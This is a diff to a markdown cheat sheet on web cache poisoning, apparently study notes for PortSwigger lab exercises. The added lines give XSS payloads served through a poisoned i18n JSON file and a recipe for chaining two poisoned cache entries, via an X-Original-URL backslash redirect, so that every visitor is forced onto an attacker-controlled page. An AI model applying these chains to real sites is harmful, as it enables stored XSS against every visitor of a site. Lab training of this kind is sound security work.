@@ -45,7 +45,21 @@ X-Forwarded-Host: attacker.net  ->  <body data-site-root="https://attacker.net/"
 ```
 Browse the site with a `X-Forwarded-Host: id.collaborator` match/replace rule to see which pages make
 a JS-driven request to your host; serve a malicious version of that resource (e.g. an i18n JSON with
-`{"Show more":"<svg onload=alert(1)>"}`) -> stored DOM XSS for everyone who sees that text.
+`{"Show more":"<svg onload=alert(1)>"}`) -> stored DOM XSS for everyone who sees that text. The JSON
+is fetched cross-origin, so the exploit server must return `Access-Control-Allow-Origin: *`. If the
+JSON sink reflects into `innerHTML`, `<img src=x onerror=...>` fires (a bare `<script>` would not).
+
+### Flipping a GATED client-side sink via a cached redirect (chain two cache entries)
+The DOM sink may only run under a condition the attacker doesn't control, e.g.
+`lang in j && lang.toLowerCase() != 'en' && translate(j[lang]...)` - it skips English users, and the
+`lang` comes from the victim's own cookie. You cannot set the victim's cookie, so flip it with a
+SECOND cached entry: find a request that server-side sets the cookie (`POST /setlang/es` -> `Set-Cookie:
+lang=es` + redirect), but that response is usually uncacheable because of `Set-Cookie`. Look for a path
+NORMALIZATION redirect you CAN cache: if the app accepts backslashes and 302-normalizes them,
+`GET /` with `X-Original-URL: /setlang\es` returns a cacheable 302 -> `/setlang/es`. Poison `/` with
+that (forces every visitor, including English users, through `/setlang/es` -> onto the poisoned
+localized page) AND poison the localized page's JSON import in parallel; keep both entries poisoned
+until the victim lands. (PortSwigger "Combining web cache poisoning vulnerabilities", EXPERT.)
 
 ## Route poisoning (SaaS / multi-tenant)
 `X-Forwarded-Host`/`X-Forwarded-Server` used for INTERNAL routing: register on the SaaS (HubSpot,
